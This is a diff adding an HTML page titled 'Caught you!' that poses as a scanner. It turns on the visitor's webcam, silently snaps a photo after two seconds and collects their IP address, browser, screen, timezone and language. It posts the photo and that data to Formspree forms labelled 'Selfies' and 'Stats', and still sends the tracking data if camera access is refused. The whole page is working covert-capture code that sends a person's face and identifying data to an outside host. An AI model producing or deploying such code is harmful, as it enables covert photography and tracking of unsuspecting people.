@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Caught you!</title>
+    <style>
+        body { 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            text-align: center; 
+            background: #0f0f0f; 
+            color: #e0e0e0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        video { 
+            width: 320px; 
+            height: 240px; 
+            background: #000; 
+            border-radius: 8px;
+            transform: scaleX(-1); /* Mirror effect */
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.2);
+        }
+        canvas { display: none; }
+        #status { margin-top: 20px; font-size: 16px; min-height: 24px; }
+        .loading { animation: pulse 1s infinite; }
+        @keyframes pulse { 0% { opacity: 0.5; } 50% { opacity: 1; } 100% { opacity: 0.5; } }
+        
+        /* Hidden input to store metadata temporarily if needed */
+        #meta-input { display: none; }
+    </style>
+</head>
+<body>
+
+    <h2>Scanning...</h2>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+    <div id="status">Initializing camera...</div>
+
+    <!-- Replace these IDs -->
+    <script>
+        const VIDEO_FORM_ID = "xkjbbyba"; // Formspree ID for Selfies
+        const TRAFFIC_FORM_ID = "xdezzbde"; // Formspree ID for Stats
+        
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const status = document.getElementById('status');
+
+        // Helper: Get Metadata
+        async function getMetadata() {
+            let ip = "Unknown";
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                ip = (await res.json()).ip;
+            } catch(e) {}
+
+            return {
+                ip: ip,
+                userAgent: navigator.userAgent,
+                screenRes: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                language: navigator.language,
+                timestamp: new Date().toISOString(),
+                connectionType: navigator.connection ? navigator.connection.effectiveType : "unknown",
+                batteryLevel: null,
+                hasCamera: true
+            };
+        }
+
+        // Helper: Send Data
+        async function sendData(formId, formData) {
+            try {
+                await fetch(`https://formspree.io/f/${formId}`, {
+                    method: 'POST',
+                    body: formData,
+                    headers: { 'Accept': 'application/json' }
+                });
+            } catch (e) {
+                console.error("Send failed", e);
+            }
+        }
+
+        // Main Logic
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    status.textContent = "Capturing...";
+                    
+                    // Wait 2 seconds for auto-focus/exposure
+                    setTimeout(async () => {
+                        // 1. Capture Selfie
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const photoData = canvas.toDataURL('image/jpeg', 0.8);
+
+                        // 2. Get Metadata
+                        const meta = await getMetadata();
+
+                        // 3. Prepare & Send Selfie
+                        const selfieForm = new FormData();
+                        selfieForm.append('selfie', photoData.split(',')[1], `selfie_${Date.now()}.jpg`);
+                        selfieForm.append('metadata', JSON.stringify(meta));
+                        await sendData(VIDEO_FORM_ID, selfieForm);
+
+                        // 4. Prepare & Send Traffic Data
+                        const trafficForm = new FormData();
+                        trafficForm.append('data', JSON.stringify(meta));
+                        await sendData(TRAFFIC_FORM_ID, trafficForm);
+
+                        status.textContent = "All data sent successfully.";
+                        status.style.color = "#4caf50";
+                    }, 2000);
+                };
+            })
+            .catch(err => {
+                console.warn("Camera denied:", err);
+                status.textContent = "Camera blocked. Sending traffic data only...";
+                
+                // Even if camera fails, send traffic data
+                (async () => {
+                    const meta = await getMetadata();
+                    meta.hasCamera = false;
+                    
+                    const trafficForm = new FormData();
+                    trafficForm.append('data', JSON.stringify(meta));
+                    await sendData(TRAFFIC_FORM_ID, trafficForm);
+                    
+                    status.style.color = "#ff9800";
+                })();
+            });
+    </script>
+</body>
+</html>
